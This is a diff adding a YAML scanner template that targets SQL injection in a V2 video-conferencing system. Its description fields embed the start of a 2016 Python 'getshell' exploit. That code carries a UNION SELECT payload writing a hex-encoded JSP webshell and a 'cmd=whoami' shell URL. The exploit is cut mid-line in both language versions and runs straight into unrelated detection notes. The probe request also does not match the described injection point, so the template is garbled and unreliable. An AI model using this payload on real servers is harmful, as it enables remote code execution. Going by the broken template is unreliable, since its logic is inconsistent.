@@ -1,0 +1,132 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0468
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /V2ConferenceCmd.jsp
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: V2_Conference_GetShell
+    Description: |-
+      #!/usr/bin/env python
+      # -*- coding:utf-8 -*-
+      # V2视频会议系统 bulletinAction.do SQL注入漏洞 EXP
+      # Author:CF_HB
+      # 时间：2016年6月6日
+      # 漏洞参考地址: http://www.wooyun.org/bugs/wooyun-2015-0143276
+      ## exp : http://xxx.xxx.xxx.xxx/xx/V2ConferenceCmd.jsp?cmd=whoami
+
+      import requests
+      import argparse
+      from urlparse import urlparse, urlunparse
+      import time
+
+      banner = u'''\
+      # V2视频会议系统 bulletinAction.do SQL注入漏洞 EXP
+      # Author:CF_HB
+      # 时间：2016年6月6日
+      # 漏洞参考地址: http://www.wooyun.org/bugs/wooyun-2015-0143276
+      # exp : http://xxx.xxx.xxx.xxx/xx/V2ConferenceCmd.jsp?cmd=whoami
+          python exp.py -u http://xxx.xxx.xxx.xxx/xx/
+      '''
+
+      def getshell(url):
+          exp = "/Conf/jsp/systembulletin/bulletinAction.do?operator=modify&sysId=1 UNION SELECT 1,2,3,4,0x497420776F726B7321DA3C2540207061676520636F6E74656E74547970653D22746578742F68746D6C3B2063686
+      注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+      应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+    Solution: 使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+    AffectedProducts: 官方未标注具体受影响版本
+  en:
+    Name: V2_Conference_GetShell
+    Description: |-
+      #!/usr/bin/env python
+      # -*- coding:utf-8 -*-
+      # V2视频会议系统 bulletinAction.do SQL注入漏洞 EXP
+      # Author:CF_HB
+      # 时间：2016年6月6日
+      # 漏洞参考地址: http://www.wooyun.org/bugs/wooyun-2015-0143276
+      ## exp : http://xxx.xxx.xxx.xxx/xx/V2ConferenceCmd.jsp?cmd=whoami
+
+      import requests
+      import argparse
+      from urlparse import urlparse, urlunparse
+      import time
+
+      banner = u'''\
+      # V2视频会议系统 bulletinAction.do SQL注入漏洞 EXP
+      # Author:CF_HB
+      # 时间：2016年6月6日
+      # 漏洞参考地址: http://www.wooyun.org/bugs/wooyun-2015-0143276
+      # exp : http://xxx.xxx.xxx.xxx/xx/V2ConferenceCmd.jsp?cmd=whoami
+          python exp.py -u http://xxx.xxx.xxx.xxx/xx/
+      '''
+
+      def getshell(url):
+          exp = "/Conf/jsp/systembulletin/bulletinAction.do?operator=modify&sysId=1 UNION SELECT 1,2,3,4,0x497420776F726B7321DA3C2540207061676520636F6E74656E74547970653D22746578742F68746D6C3B2063686
+      The injected payload makes the database throw an error; a match is declared when the response body shows database error markers — the error indicates that the injected content reached the SQL syntax layer and the application does not suppress errors.
+      No match when the application returns a unified error page or disables detailed errors (switch to a Boolean-based or time-based blind injection template instead); the error marker list can be added to or trimmed according to the target database dialect.
+    Solution: Use parameterized queries/prepared statements; disable detailed database error output and return a unified error page in production.
+    AffectedProducts: The corpus does not specify exact versions (see the original References links)
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: http://www.wooyun.org/bugs/wooyun-2015-0143276
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
